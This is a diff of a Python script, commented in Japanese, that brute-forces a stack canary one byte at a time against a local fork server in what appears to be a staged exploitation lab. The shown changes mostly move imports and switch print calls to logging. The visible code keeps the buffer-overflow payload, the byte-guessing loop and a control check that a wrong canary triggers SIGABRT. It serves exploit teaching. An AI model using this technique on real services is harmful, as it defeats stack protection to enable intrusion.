@@ -1,9 +1,4 @@
-"""exploit_fork.py の段階。"""
-from .common import *  # noqa: F401,F403
-
-from . import marker as stage_marker
-# -*- coding: utf-8 -*-
-"""fork サーバで canary を1バイトずつ総当たりする（x64 / qemu 越し）。aarch64 の Lv13 と対。
+"""fork サーバで canary を1バイトずつ総当たりする（x64 / qemu 越し）。aarch64 の Lv13 と対（exploit_fork.py の段階）。
 
 題材は `hello_fork`（既定の防御 = canary 有効・PIE 有効・NX・Full RELRO のまま）。
 1 レコードごとに fork して子で `memcpy` するので、**カナリアは子ごとに同じ値**になる。
@@ -16,6 +11,9 @@ from . import marker as stage_marker
 LSB は 0x00 と分かっているので 7 バイト × 平均 128 回 ≈ 900 fork。最後に
 「回収した値で通る」「わざと間違えると SIGABRT」の両方を確かめる（対照実験）。
 """
+from .common import *
+
+from . import marker as stage_marker
 
 
 
@@ -69,7 +67,7 @@ def main():
                 break
             ans = srv.ask(b"A" * BUF + known + bytes([guess]))
             if ans is None:
-                print("fork サーバが応答しない（時間切れ／切断）。判定を続けない")
+                log.failure("fork サーバが応答しない（時間切れ／切断）。判定を続けない")
                 srv.close()
                 return 1
             if ans == b"child exit 0":
@@ -77,22 +75,22 @@ def main():
                 tries.append(guess + 1)
                 break
         if hit is None:
-            print("canary を確定できなかった")
+            log.failure("canary を確定できなかった")
             srv.close()
             return 1
         known += bytes([hit])
 
-    print(f"canary={known.hex()} 試行={tries} 合計={sum(tries)} fork={srv.forks}")
+    log.success(f"canary={known.hex()} 試行={tries} 合計={sum(tries)} fork={srv.forks}")
 
     good_ans = srv.ask(b"A" * BUF + known)
     bad_ans = srv.ask(b"A" * BUF + b"\x00" + b"\xff" * 7)
     if good_ans is None or bad_ans is None:
-        print("対照実験で fork サーバが応答しない")
+        log.failure("対照実験で fork サーバが応答しない")
         srv.close()
         return 1
     good = good_ans == b"child exit 0"
     bad = bad_ans == b"child signal 6"
-    print(f"回収した値で通す={good} / わざと間違えると SIGABRT={bad} fork={srv.forks}")
+    log.info(f"回収した値で通す={good} / わざと間違えると SIGABRT={bad} fork={srv.forks}")
     srv.close()
 
     if good and bad:
